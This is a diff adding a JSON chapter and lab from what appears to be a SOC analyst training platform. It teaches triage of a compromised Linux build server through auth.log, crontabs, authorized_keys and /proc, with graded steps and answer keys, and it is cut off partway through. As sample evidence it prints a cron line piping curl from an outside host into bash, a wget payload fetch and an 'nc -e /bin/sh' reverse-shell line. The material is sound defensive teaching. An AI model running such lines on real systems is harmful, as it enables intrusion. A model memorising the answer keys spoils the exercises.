@@ -1,0 +1,1042 @@
+{
+ "id": "V0-C04",
+ "volume": 0,
+ "n": 4,
+ "tier": "soc100",
+ "week": 2,
+ "title": "Linux in One Sitting",
+ "tenant": "Apex Software Development Group",
+ "mentor": "Communications Coach (Collaborative Coach persona)",
+ "attack": [
+  "T1053.003",
+  "T1543.002",
+  "T1098.004"
+ ],
+ "source": "V0-C04-Linux-in-One-Sitting.md",
+ "read": [
+  {
+   "h": "Cold open",
+   "md": "A developer's build server at Apex has been \"slow\" for a week. Ops blamed the nightly builds. The actual cause, sitting in plain sight in `crontab -l` output nobody ran:\n\n```\n*/15 * * * * curl -s http://185.156.x.x/k.sh | bash > /dev/null 2>&1\n```\n\nEvery fifteen minutes, for nine days, the server politely re-downloaded and executed its own compromise. Linux intrusions are rarely subtle. They are just unwatched."
+  },
+  {
+   "h": "Why this matters",
+   "md": "Linux runs the servers that matter (web, build, database, container hosts), and it is chronically under-instrumented compared to Windows fleets. When you do get Linux telemetry, a small map of where things live turns you from tourist into investigator."
+  },
+  {
+   "h": "Concepts",
+   "md": "**Authentication:** `/var/log/auth.log` (Debian) or `/var/log/secure` (RHEL). SSH accepts/failures, sudo usage, user/group changes. The three lines to recognise instantly:\n\n```\nAccepted publickey for deploy from 10.4.2.17\nFailed password for invalid user admin from 45.95.x.x (× 3,000 = brute force)\nsession opened for user root by (uid=0)\n```\n\n**Persistence, in order of attacker popularity:**\n\n| Mechanism | Where to look |\n|---|---|\n| Cron | `/etc/crontab`, `/etc/cron.d/`, `/var/spool/cron/crontabs/<user>` |\n| Systemd units & timers | `/etc/systemd/system/`, `~/.config/systemd/user/` |\n| SSH authorized_keys | `~/.ssh/authorized_keys`: an added key is a durable backdoor (T1098.004) |\n| Shell init | `~/.bashrc`, `~/.profile`, `/etc/profile.d/` |\n| New/modified binaries in PATH | `/usr/local/bin`, `/tmp`, `/dev/shm` (execution from the last two is rare, and worth explaining) |\n\n**Execution history:** `~/.bash_history` (trivially deleted: a missing `.bash_history` on an active account is an anomaly to explain), `auditd` execve records, and process accounting if enabled.\n\n**/proc is live truth.** `/proc/<pid>/exe` (real binary, even if deleted on disk), `/proc/<pid>/cmdline`, `/proc/<pid>/cwd`, `/proc/net/tcp`. A process whose exe is `(deleted)` and whose cwd is `/tmp` is nearly always hostile.\n\n**Privilege:** sudo events in auth.log; setuid binaries (`find / -perm -4000`); new UID-0 accounts in `/etc/passwd`."
+  },
+  {
+   "h": "Worked example",
+   "md": "Triaging the Apex box in six commands:\n\n```bash\nlast -20 # who logged in, from where\ngrep -c \"Failed password\" auth.log # brute-force pressure\ncrontab -l; ls /etc/cron.d/ # cron persistence → finds k.sh line\ncat ~/.ssh/authorized_keys # extra key present? → one unknown key\nls -la /tmp /dev/shm # staging dirs → /tmp/.X11/ kworker\nps auxf | less # tree view → 'kworker' owned by user 'deploy', 380% CPU\n```\n\nFindings compose the story: brute-forced or key-planted access → cron persistence → cryptominer disguised as a kernel thread name (`kworker` is a kernel process; kernel threads never appear as user-owned binaries in `/tmp`)."
+  },
+  {
+   "h": "Common failure modes",
+   "md": "1. Only checking user crontabs and missing `/etc/cron.d/` and systemd timers.\n2. Treating a missing `.bash_history` as \"no evidence\" instead of an anomaly to explain.\n3. Trusting process names (`kworker`, `[kthreadd]`) without checking owner and `/proc/<pid>/exe`.\n4. Forgetting authorized_keys: the quietest, most durable Linux backdoor."
+  },
+  {
+   "h": "Detection corner",
+   "md": "A detection team would keep rules like these: `cron_curl_pipe_bash.yml`, `authorized_keys_modified.yml` and `execution_from_tmp_devshm.yml`. Wazuh ships FIM rules for authorized_keys out of the box."
+  },
+  {
+   "h": "Recap",
+   "md": "- Linux persistence is a short checklist: cron, systemd, authorized_keys, shell init, PATH.\n- auth.log tells you who got in; /proc tells you what's running *right now*, regardless of what disk claims.\n- A missing history on an active account is an anomaly to explain. Execution from /tmp or /dev/shm is rare, and worth explaining.\n- Under-instrumentation is the real adversary; note every telemetry gap you hit.\n\n*Next: Networking you cannot skip.*"
+  }
+ ],
+ "task": {
+  "title": "Find how the attacker got into the Apex build server and stayed",
+  "obj": "Both ways the attacker kept access to the Apex build server are found and described, the way in is proved from the logs, and the entry is written as one five-element sentence.",
+  "owner": "Incident Responder",
+  "hrs": 1.25,
+  "skill": "Triaging a compromised Linux host: checking the persistence locations and reading auth.log for initial access.",
+  "card": {
+   "do": "You get the file bundle from the Apex Software Development Group build server. You will find the two ways the attacker kept access and describe the scheduled one. Then you will work out how they first got in, pick the evidence that proves it, and write the entry event as a sentence.",
+   "read": "Concepts (authentication, the persistence table, /proc), the Worked example and Common failure modes. In the lab: the crontab, /etc/cron.d/, the systemd listing, authorized_keys with the key register, the ps and /proc extracts, and the auth.log extract.",
+   "deliver": "A short findings note: the two persistence mechanisms, the way in with its evidence, and the entry event in five-element form."
+  },
+  "subs": [
+   {
+    "code": "FIND-NOTE",
+    "name": "Linux findings note",
+    "fmt": "Platform (automatic)"
+   }
+  ],
+  "krs": [
+   {
+    "t": "Both ways the attacker kept access are found and described",
+    "steps": [
+     1,
+     2,
+     3
+    ]
+   },
+   {
+    "t": "The way in is named and proved from the logs",
+    "steps": [
+     4,
+     5
+    ]
+   },
+   {
+    "t": "The entry event is written as a five-element sentence",
+    "steps": [
+     6
+    ]
+   }
+  ],
+  "msg": {
+   "at": 3,
+   "role": "Client IT Manager",
+   "text": "Apex IT here. Thanks for the quick find. Ops has removed that cron line and killed the busy program, and the CPU is back to normal. The developers need the server for tonight's build. Are we fine to call it clean and close this today?",
+   "opt": [
+    "Yes. The job and the program are gone and the load is normal, so the server can go back into use tonight.",
+    "Almost. Restart the server so nothing is left running in memory, then it is clean and can be closed today.",
+    "Not yet. Removing the job leaves their other way back in, and we still do not know how they first got in."
+   ],
+   "ans": 2,
+   "why": "The chapter treats Linux persistence as a checklist of several places, and names authorized_keys as the quietest, most durable backdoor that people forget. Clearing one mechanism and the running program leaves the others, and the way in, untouched.",
+   "reasons": [
+    "The server goes back into use with the attacker's other way in still in place. They return when they like and the job reappears, because only the visible symptom was removed.",
+    "A restart clears what is running, not what is stored. Anything that grants or renews access survives it, so the server is declared clean with the door still open.",
+    "The server stays out of use a little longer while the rest of the persistence checklist and the way in are dealt with. That is what makes 'clean' true."
+   ],
+   "ref": "Common failure modes"
+  },
+  "converted": true
+ },
+ "lab": {
+  "id": "V0-L4",
+  "title": "Lab 0.4: find how they got in and how they stayed",
+  "brief": "You get the file bundle from the Apex build server. You will find the two ways the attacker kept access, work out how they first got in, and write the entry event as a five-element sentence.",
+  "dataset": "Written for the platform: the apex-buildserver file bundle (auth.log, crontabs, authorized_keys, ps output, /proc extracts), Tier 0",
+  "artifact": "A short findings note in the five-element form",
+  "rubric": [
+   [
+    "Both persistence mechanisms",
+    50
+   ],
+   [
+    "Initial access with evidence",
+    35
+   ],
+   [
+    "Schema sentence",
+    15
+   ]
+  ],
+  "steps": [
+   {
+    "n": 1,
+    "kind": "fill",
+    "t": "Before you open any file, take three facts from the bundle note that every later step leans on. Type each one as the note gives it.",
+    "pts": 3,
+    "data": [
+     {
+      "type": "text",
+      "title": "The apex-buildserver bundle",
+      "md": "The bundle holds an auth.log extract, the deploy user's crontab, the contents of /etc/cron.d/, a listing of /etc/systemd/system/, the deploy user's authorized_keys with its modification time, a `ps` extract and two /proc entries. All times are server time, which is UTC. The server has been \"slow\" for a week."
+     }
+    ],
+    "o": "Done when: three facts from the bundle note are typed, each as the note gives it.",
+    "help": {
+     "why": "On a Linux host the evidence is spread over a handful of files. Knowing the map first stops you searching one place and missing the rest.",
+     "h1": "Each box asks for one thing the note states once. Find the part of the note by its subject.",
+     "h3": "Read the label of the box, find the part of the note on that subject and take the one value the label asks for. The note names more than one folder. Use the chapter's persistence table to tell which folder belongs to which mechanism before you copy one."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the persistence table: which folder goes with which mechanism"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the list of what was collected, whose files they are, and the sentence about times"
+     }
+    ],
+    "fields": [
+     {
+      "label": "Time zone of every time in the bundle",
+      "ans": "UTC",
+      "accept": [
+       "UTC+0",
+       "UTC+00:00",
+       "UTC +0",
+       "UTC+0000",
+       "+0000",
+       "GMT",
+       "Z",
+       "Zulu",
+       "UTC (server time)",
+       "server time (UTC)",
+       "server time, UTC",
+       "server time UTC",
+       "Coordinated Universal Time"
+      ]
+     },
+     {
+      "label": "Account whose crontab and authorized_keys were collected",
+      "ans": "deploy",
+      "accept": [
+       "deploy user",
+       "the deploy user",
+       "user deploy",
+       "deploy account",
+       "the deploy account"
+      ]
+     },
+     {
+      "label": "Folder that was listed so systemd units and timers can be checked",
+      "ans": "/etc/systemd/system/",
+      "accept": [
+       "/etc/systemd/system",
+       "etc/systemd/system",
+       "etc/systemd/system/",
+       "/etc/systemd/system/ listing",
+       "listing of /etc/systemd/system/"
+      ]
+     }
+    ],
+    "why": "The note says all times are server time, which is UTC, so the log times and the key file's time can be compared directly, with no converting. The crontab and the authorized_keys file are the deploy user's. That is the only user crontab in the bundle, so any other account's crontab is a gap to note, not a clean result. /etc/systemd/system/ is the folder listed for systemd; /etc/cron.d/ is also in the note, but it is the system cron folder, a different row of the persistence table.",
+    "how": {
+     "work": "At work, an L1 analyst does this when a file bundle arrives from a host: before opening anything, they note what was collected, from which account, and what clock the times use.",
+     "job": "Take three facts from the bundle note and type each one as the note gives it.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will read the note that came with the bundle and type three facts from it.\nEvery later step depends on what the note says."
+      },
+      {
+       "k": "where",
+       "x": "`Read first`, above the answer form, lists every place this step's facts are: its evidence tabs and a section of the reading.\nOpened, it gives one line on what to look for in each place.\nEvery step has one, so look at it before you answer.",
+       "on": "readfirst"
+      },
+      {
+       "k": "where",
+       "x": "The bundle note is one paragraph: a list of what was collected, then a sentence about the times, then the complaint that started the case.\nEach item in the list names a file or a folder and, for some, the user it belongs to.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "In the reading's persistence table, the right-hand column gives the folder or file for each mechanism.\nThe note lists paths without saying what each is for, so use the table to tell which item covers which mechanism.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a bundle note says 'The bundle holds two web access logs and an Apache config for host web-07.'\nA question asks how many access logs were collected. Find the list: the first item reads 'two web access logs'. You type 2 and leave out the words around it.\nOne value, from one place, in the form the question asks for."
+      },
+      {
+       "k": "you",
+       "x": "Start with the first box. Read its label, find the sentence or list item on that subject, and type the value as the note prints it.\nFor a path, keep the slashes.\nThen do the second and third boxes in order. Each box takes one short value, not a sentence."
+      },
+      {
+       "k": "check",
+       "x": "Each box is checked on its own against the note, ignoring capitals and extra spaces, and each is worth a third of the step. On every step of this task your first answer is final, so reread the label before you type."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another server's bundle note. Type two facts from it as the note gives them.",
+      "data": {
+       "type": "text",
+       "title": "The cloudhost-web bundle",
+       "md": "The bundle holds a `last` listing, the www-data user's crontab, the contents of /etc/cron.hourly/ and a listing of /home/ops/.ssh/. All times are server time, which is Philippine time. The server has been \"flapping\" for three days."
+      },
+      "fields": [
+       {
+        "label": "Account whose crontab was collected",
+        "key": "www-data",
+        "also": [
+         "the www-data user",
+         "www-data user",
+         "user www-data"
+        ]
+       },
+       {
+        "label": "Folder whose listing was collected for keys",
+        "key": "/home/ops/.ssh/",
+        "also": [
+         "/home/ops/.ssh",
+         "home/ops/.ssh"
+        ]
+       }
+      ],
+      "yes": "The note names the www-data user's crontab, and the listing taken for keys is of /home/ops/.ssh/, written as the note prints it.",
+      "no": "Find the list item on each subject and copy its value as the note writes it, keeping the slashes in a path."
+     }
+    }
+   },
+   {
+    "n": 2,
+    "kind": "multi",
+    "t": "Tick every way the attacker has kept access to this server.",
+    "pts": 27,
+    "data": [
+     {
+      "type": "log",
+      "title": "crontab -l -u deploy",
+      "lines": [
+       "# m h dom mon dow command",
+       "17 1 * * * /opt/apex/bin/prune-build-cache.sh",
+       "*/15 * * * * curl -s http://198.51.100.23/k.sh | bash > /dev/null 2>&1"
+      ]
+     },
+     {
+      "type": "log",
+      "title": "/etc/cron.d/ (file names and contents)",
+      "lines": [
+       "== /etc/cron.d/logrotate-apex ==",
+       "17 3 * * 0 root /usr/sbin/logrotate /etc/logrotate.d/apex-build",
+       "== /etc/cron.d/sysstat ==",
+       "5-55/10 * * * * root command -v debian-sa1 > /dev/null && debian-sa1 1 1"
+      ]
+     },
+     {
+      "type": "log",
+      "title": "ls /etc/systemd/system/ and the timer",
+      "lines": [
+       "apex-nightly-build.service  apex-nightly-build.timer  build-agent.service",
+       "== apex-nightly-build.timer ==",
+       "[Timer]",
+       "OnCalendar=*-*-* 01:30:00",
+       "Unit=apex-nightly-build.service"
+      ]
+     },
+     {
+      "type": "log",
+      "title": "/home/deploy/.ssh/authorized_keys",
+      "lines": [
+       "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Key register",
+      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+     },
+     {
+      "type": "table",
+      "title": "ps auxf (extract)",
+      "h": [
+       "User",
+       "PID",
+       "%CPU",
+       "Started",
+       "Command"
+      ],
+      "r": [
+       [
+        "root",
+        "1",
+        "0.0",
+        "Jul 18",
+        "/sbin/init"
+       ],
+       [
+        "root",
+        "2",
+        "0.0",
+        "Jul 18",
+        "[kthreadd]"
+       ],
+       [
+        "root",
+        "187",
+        "0.1",
+        "Jul 18",
+        "[kworker/u8:2-events_unbound]"
+       ],
+       [
+        "deploy",
+        "31877",
+        "380.0",
+        "Jul 20",
+        "/tmp/.X11/kworker --donate-level 1 -o pool.mine.example:3333"
+       ]
+      ]
+     },
+     {
+      "type": "log",
+      "title": "/proc/31877 (extract)",
+      "lines": [
+       "exe -> /tmp/.X11/kworker (deleted)",
+       "cwd -> /tmp/.X11"
+      ]
+     }
+    ],
+    "opt": [
+     "The */15 entry in deploy's crontab",
+     "The logrotate-apex file in /etc/cron.d/",
+     "The second key in deploy's authorized_keys",
+     "The apex-nightly-build timer",
+     "The process running from /tmp/.X11",
+     "The build-ci@apex key"
+    ],
+    "ans": [
+     0,
+     2
+    ],
+    "why": "The crontab line re-runs a downloaded script every 15 minutes, and the ops@mail key is not the approved build-ci@apex key, so it is a planted backdoor. The /etc/cron.d files and the nightly timer are ordinary jobs. The process in /tmp is tempting, because the chapter lists /tmp as a place to look, but it is what the persistence launches, not a way back in: /proc shows its file is already deleted from disk, so once it is killed nothing there can start it again.",
+    "o": "Done when: your ticks are the things that would bring the attacker back.",
+    "help": {
+     "why": "Killing what is running fixes nothing if something will start it again. Every way back in has to be found before the host is cleaned.",
+     "h1": "Ask of each option: would this bring the attacker back after a restart? Something that is merely running is a different kind of finding.",
+     "h3": "Go down the chapter's list of places one at a time and open the matching block. Read every line of each block and write what it is. Then tick the options your notes support."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the persistence table: each mechanism and where to look"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "what each scheduled line runs, and where it comes from"
+     },
+     {
+      "k": "data",
+      "block": 4,
+      "find": "which key is approved for the account"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this on any Linux host believed compromised: walks the persistence checklist place by place and separates what gives access from normal jobs and from symptoms.",
+     "job": "Tick every item that would let the attacker back in or run their code again.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will go through the server's scheduled jobs, keys and running processes and tick each thing that would bring the attacker back.\nAt the end you have the list of what must be removed before anyone can call the server clean."
+      },
+      {
+       "k": "where",
+       "x": "The persistence table lists the mechanisms and where each one lives.\nUse it to know which blocks to open.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "where",
+       "x": "The blocks follow the checklist: scheduled jobs first, then keys, then processes.\nRead every line of every block, and write one line of your own for each: what it is.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a stock room has twelve labelled shelves and one list of what should be on each.\nYou go shelf by shelf and write a line for each: what is there.\nOnly when every shelf has a line do you decide which ones need attention."
+      },
+      {
+       "k": "you",
+       "x": "Take the options one at a time and open the block each one names.\nWrite what each one is, then tick the options your notes support.\nLeave out any option your notes do not support."
+      },
+      {
+       "k": "check",
+       "x": "A right tick earns its share of the points. A wrong tick takes one right tick away, so ticking all six earns nothing. The step is marked right only when your ticks are exactly the full set."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "Practise on another server. The approved accounts are ci and ops. Tick everything that would let an attacker back in or run their code again.",
+      "data": {
+       "type": "text",
+       "title": "build-03 bundle: ci shell file and passwd",
+       "md": "```\n== /home/ci/.bashrc (end) ==\nexport PATH=$PATH:/opt/tools\nnc -e /bin/sh 192.0.2.140 4444 &\n== /etc/passwd (end) ==\nops:x:1005:1005::/home/ops:/bin/sh\nsvc-bkp:x:0:0::/root:/bin/sh\n```"
+      },
+      "opt": [
+       "The PATH line in ci's .bashrc",
+       "The nc line in ci's .bashrc",
+       "The ops account in /etc/passwd",
+       "The svc-bkp account in /etc/passwd",
+       "The ci account itself"
+      ],
+      "key": [
+       1,
+       3
+      ],
+      "yes": "The shell line opens a connection to an outside address each time ci logs in, and svc-bkp is an account with user id 0 that nobody approved. The PATH line and the approved ops account are ordinary.",
+      "no": "For each item ask what it is, who put it there and what it would let someone do later. Compare each account with the approved list."
+     }
+    }
+   },
+   {
+    "n": 3,
+    "kind": "fill",
+    "t": "Describe the crontab entry: type what it fetches, from where, and whose crontab holds it.",
+    "pts": 20,
+    "data": [
+     {
+      "type": "log",
+      "title": "crontab -l -u deploy",
+      "lines": [
+       "# m h dom mon dow command",
+       "17 1 * * * /opt/apex/bin/prune-build-cache.sh",
+       "*/15 * * * * curl -s http://198.51.100.23/k.sh | bash > /dev/null 2>&1"
+      ]
+     }
+    ],
+    "fields": [
+     {
+      "label": "Script it downloads",
+      "ans": "k.sh",
+      "accept": [
+       "/k.sh",
+       "k.sh script",
+       "http://198.51.100.23/k.sh",
+       "198.51.100.23/k.sh",
+       "hxxp://198.51.100[.]23/k.sh"
+      ]
+     },
+     {
+      "label": "Address it downloads from",
+      "ans": "198.51.100.23",
+      "accept": [
+       "http://198.51.100.23/k.sh",
+       "http://198.51.100.23",
+       "http://198.51.100.23/",
+       "198.51.100.23/k.sh",
+       "198.51.100.23/",
+       "198.51.100[.]23",
+       "198[.]51[.]100[.]23",
+       "hxxp://198.51.100[.]23",
+       "hxxp://198.51.100[.]23/k.sh"
+      ]
+     },
+     {
+      "label": "Account whose crontab holds it",
+      "ans": "deploy",
+      "accept": [
+       "deploy user",
+       "the deploy user",
+       "user deploy",
+       "deploy account",
+       "deploy's"
+      ]
+     }
+    ],
+    "why": "The line pipes `curl -s http://198.51.100.23/k.sh` into bash, so the script is k.sh and the address is 198.51.100.23. It was listed with `crontab -l -u deploy`, so the account is deploy, not root: bash runs the script as the crontab's owner. The first line of that crontab, prune-build-cache.sh, is a normal job that runs a local file and downloads nothing.",
+    "o": "Done when: you have typed what the entry downloads, the address it comes from and the account whose crontab holds it.",
+    "help": {
+     "why": "A persistence finding has to be precise enough to act on: what to block, what to remove and on which account.",
+     "h1": "One line in this file is ordinary. Read the other one from left to right.",
+     "h3": "Split the line into its schedule and its command. In the command, find the tool that fetches, the address it fetches from and the file name at the end of that address. For the account, read the command that was used to list this crontab."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Cold open",
+      "find": "the same kind of line, and what it does every fifteen minutes"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the command part of the last line, and the title of the block"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when a hostile scheduled job is found: pulls out what it fetches, from where and on which account, so the address can be blocked and the entry removed.",
+     "job": "Take the hostile crontab line apart and type what it downloads, from where, and whose crontab holds it.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will take the hostile crontab line apart and type three values from it.\nAt the end the finding is exact enough for someone else to block the download and remove the job without opening the file."
+      },
+      {
+       "k": "where",
+       "x": "Each line of the crontab block has five schedule fields, then the command.\nRead the whole block, then work out which line each box is asking about.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented line, in a file under /etc/cron.d/: */20 * * * * svc-web /usr/local/bin/sync.sh. This kind of file has an account name between the schedule and the command.\nSchedule: every 20 minutes. Account: svc-web, the word just before the command. Program it runs: sync.sh.\nA different listing may show its owner in a different place, so read the whole block."
+      },
+      {
+       "k": "you",
+       "x": "Take the line this step is about.\nRead each box's label and ask which part of the line, or of the block, answers it.\nType each value as it is printed, without the words around it."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another server's crontab. Type two values from its hostile line.",
+      "data": {
+       "type": "log",
+       "title": "crontab -l -u svc-ci",
+       "lines": [
+        "0 4 * * * /usr/bin/apt-get update",
+        "*/5 * * * * wget 192.0.2.7/m -O /tmp/m",
+        "15 5 * * 1 /usr/local/bin/rotate.sh"
+       ]
+      },
+      "fields": [
+       {
+        "label": "Tool the hostile line uses to download",
+        "key": "wget",
+        "also": [
+         "wget command",
+         "the wget command"
+        ]
+       },
+       {
+        "label": "Folder it saves the file in",
+        "key": "/tmp",
+        "also": [
+         "/tmp/",
+         "tmp",
+         "the /tmp folder",
+         "/tmp/m"
+        ]
+       }
+      ],
+      "yes": "The hostile line uses wget to fetch a file and saves it as /tmp/m, so the folder is /tmp. The other two lines are ordinary local jobs.",
+      "no": "Pick the line that is not a local job. The tool is the first word of its command, and the folder is the start of the path after the option that saves the file."
+     }
+    }
+   },
+   {
+    "n": 4,
+    "kind": "pick",
+    "t": "How did the attacker first get in?",
+    "pts": 15,
+    "data": [
+     {
+      "type": "log",
+      "title": "auth.log (extract)",
+      "lines": [
+       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
+       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+      ]
+     },
+     {
+      "type": "log",
+      "title": "/home/deploy/.ssh/authorized_keys",
+      "lines": [
+       "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Key register",
+      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+     }
+    ],
+    "opt": [
+     "They guessed the deploy account's password",
+     "They planted a key and logged in with it",
+     "They stole the legitimate build-ci@apex key from 10.4.2.17",
+     "They exploited the build agent service"
+    ],
+    "ans": 0,
+    "why": "From 203.0.113.45 there are about 3,000 failed passwords, then 'Accepted password for deploy' at 03:58:36. authorized_keys was last changed at 04:03:17, after that login, and the first key logon from that address is a day later. A key cannot be planted before someone is in. It would change if the key file had been modified before the first accepted logon, or if there were no failures first.",
+    "o": "Done when: you have chosen how the attacker first got in.",
+    "help": {
+     "why": "Cleaning up without knowing the way in leaves the door open. The entry method decides what must be changed.",
+     "h1": "Read every line of every block and note what each one is.",
+     "h3": "Read the log line by line. For each option, find the lines that support it and the lines that rule it out. Choose the option that nothing rules out."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the three auth.log lines to recognise instantly"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the method named on each Accepted and Failed line, and the source address"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the modification time on the first line"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this before any clean-up is agreed: reads auth.log in time order to find the attacker's first logon and what kind of logon it was.",
+     "job": "Choose the way in that the evidence supports, reading each block for what it says.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will work out how the attacker first got onto the server from the three blocks shown.\nAt the end you can name the way in and say why the other explanations do not fit."
+      },
+      {
+       "k": "where",
+       "x": "In the auth.log extract, read every line.\nOn each one, note what kind of line it is and what it says.\nThe line in square brackets stands for many lines: read what it says about them.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "The key file block has a listing line, then one line per key.\nRead every line and note what each one says.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a parcel firm says a parcel was left at the back door. The records are a courier scan, a doorstep photo and a neighbour's message.\nYou write one line for each record: what it is and what it says.\nThen you pick the account of events your lines allow."
+      },
+      {
+       "k": "you",
+       "x": "For each block, write what each line is.\nFor each option, note which lines support it and which lines rule it out.\nChoose the option your notes allow, and that none of your lines rules out."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another server. How did the attacker first get in?",
+      "data": {
+       "type": "text",
+       "title": "build-04 login line and account note",
+       "md": "```\n03:12:44 jlee: password accepted\nfrom 203.0.113.200\njlee left on 3 June\naccount still active\nfirst logon since 3 June\n```"
+      },
+      "opt": [
+       "They tricked jlee into approving a sign-in prompt on a phone",
+       "They came through the server-room door and used the console",
+       "They signed in to an account that should have been closed",
+       "They used the shared admin login that the whole team knows"
+      ],
+      "key": 2,
+      "yes": "The account belongs to someone who left on 3 June and was never closed, and the first logon since then came from an outside address. A leaver cannot approve a prompt, and the account is a named one, not a shared login.",
+      "no": "Read every line: whose account it is, what its status is, and where the logon came from."
+     }
+    }
+   },
+   {
+    "n": 5,
+    "kind": "multi",
+    "t": "Tick the evidence that proves your answer to the last step.",
+    "pts": 20,
+    "data": [
+     {
+      "type": "log",
+      "title": "auth.log (extract)",
+      "lines": [
+       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
+       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+      ]
+     },
+     {
+      "type": "log",
+      "title": "/home/deploy/.ssh/authorized_keys",
+      "lines": [
+       "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Key register",
+      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+     }
+    ],
+    "opt": [
+     "Thousands of failed passwords from 203.0.113.45, then 'Accepted password for deploy' from it at 03:58:36",
+     "authorized_keys was last changed at 04:03:17, after the password logon at 03:58:36 from that address",
+     "A key logon for deploy from 10.4.2.17 on 18 July, two days before the failed passwords began",
+     "The */15 entry in deploy's crontab that downloads k.sh and runs it every quarter of an hour",
+     "A key logon for deploy from 203.0.113.45 on 21 July at 11:20:05, the day after the password logon",
+     "The process running from /tmp/.X11 that was found on the server during the sweep of its processes"
+    ],
+    "ans": [
+     0,
+     1
+    ],
